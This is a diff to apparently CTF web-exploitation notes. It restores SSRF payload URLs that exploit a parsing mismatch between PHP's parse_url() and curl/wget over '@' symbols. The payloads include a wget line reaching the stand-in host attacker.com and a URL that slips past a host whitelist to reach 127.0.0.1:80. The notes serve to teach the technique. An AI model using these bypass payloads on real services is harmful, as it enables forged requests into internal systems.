@@ -237,11 +237,11 @@ PHP's `parse_url()` treats the `@` symbol as a userinfo delimiter, interpreting 
 
 ```php
 // Server validates URL host must be ctf.example.com
-// parse_url("http://<EMAIL-REDACTED>/")
+// parse_url("http://attacker.com@ctf.example.com/")
 //   -> host: ctf.example.com (passes validation)
 
 // But wget/curl follow RFC and connect to attacker.com:
-// wget "http://<EMAIL-REDACTED>/"
+// wget "http://attacker.com@ctf.example.com/"
 //   -> Actually connects to: attacker.com
 
 // Exploit for URL shortener/fetcher:
@@ -397,11 +397,11 @@ admin_cookie = f"{cookie_random}-209"
 
 ## SSRF via parse_url/curl URL Parsing Discrepancy (33C3 CTF 2016)
 
-**Pattern (list0r):** PHP `parse_url()` and curl interpret URLs with multiple `@` symbols differently. The URL `http://[REDACTED]127.0.0.1:<EMAIL-REDACTED>/path` causes PHP to see `host = allowed.host` (passing a CIDR/domain whitelist check), while curl resolves to `127.0.0.1:80` (treating the second `@` as literal), achieving SSRF to localhost.
+**Pattern (list0r):** PHP `parse_url()` and curl interpret URLs with multiple `@` symbols differently. The URL `http://[REDACTED]127.0.0.1:80@allowed.host/path` causes PHP to see `host = allowed.host` (passing a CIDR/domain whitelist check), while curl resolves to `127.0.0.1:80` (treating the second `@` as literal), achieving SSRF to localhost.
 
 ```php
 // PHP parse_url behavior:
-parse_url("http://[REDACTED]127.0.0.1:<EMAIL-REDACTED>/path");
+parse_url("http://[REDACTED]127.0.0.1:80@allowed.host/path");
 // => ['host' => 'allowed.host', 'user' => 'what', ...]
 
 // curl behavior with same URL:
